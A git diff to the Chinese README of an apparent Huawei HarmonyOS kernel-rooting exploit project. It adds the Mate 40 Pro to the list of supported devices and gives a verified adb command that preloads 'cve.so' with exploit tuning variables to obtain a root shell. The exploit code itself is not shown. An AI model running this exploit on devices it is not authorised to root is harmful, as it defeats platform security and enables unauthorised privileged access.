@@ -17,6 +17,7 @@
 |---|---|---|---|
 | [Huawei Nova 6 5G（WLZ-AN00）](https://github.com/qwe28256/IonStack-HW/releases/tag/WLZ-AN00_5G) | HarmonyOS 4.2 | 5.10.43 | OK |
 | [Huawei MatePad Pro 10.8 WiFi（MRX-W19）](https://github.com/qwe28256/IonStack-HW/releases/tag/MRX-W19_WiFi) | HarmonyOS 4.2.0.208（104.2.0.208C00） | 5.10.43 | OK |
+| [Huawei Mate 40 Pro 5G（NOH-AN00）](https://github.com/LuckyEnough-Z/NOH-AN00-temp-root-magisk) | HarmonyOS 4.0.0.136 | 5.10.43 | 移植完成（真机 uid=0/Magisk live；运行需 `TWO_REQUEUE=1`） |
 
 
 ## 文档地图
@@ -54,6 +55,18 @@ adb shell '/dev/.hagisk_dev/hu -c id'      # uid=0(root) ... context=u:r:shell:s
 
 环境变量：`EXP_LOG=1`（日志 `/data/local/tmp/exp.log`）、`EXPLOIT_ATTEMPTS`、
 `DIAG_READ=1`（CFI 后只读诊断）、`SLIDE_ONLY=1`（仅 KASLR）。
+
+NOH-AN00（`make PROJECT=NOH-AN00`）真机验证过的配置：
+
+```
+adb shell 'LD_PRELOAD=/data/local/tmp/cve.so EXP_LOG=1 EXP_SYNC_LOG=1 \
+  SLIDE_BASE=0x<trace_dump 结果> HOG_MB=384 TWO_REQUEUE=1 EXP_NO_SYSCALL_CHECK=1 \
+  KERNEL_PAGE_TRIES=3 ROOTSVC=1 SVC_SID=73 SVC_FINAL_INIT=1 SVC_CTX_NAME=off \
+  SVC_PERM=1 SKIP_CGROUP=1 SKIP_HU=1 NO_KEEPER=1 ROOT_SHELL_ONLY=1 KEEP_PERM=1 \
+  /system/bin/true'
+```
+
+`TWO_REQUEUE=1` 是 NOH 的必需路径（EDEADLK 回滚后再 requeue，见 HANDOFF §7）。
 
 ## 代码布局
 
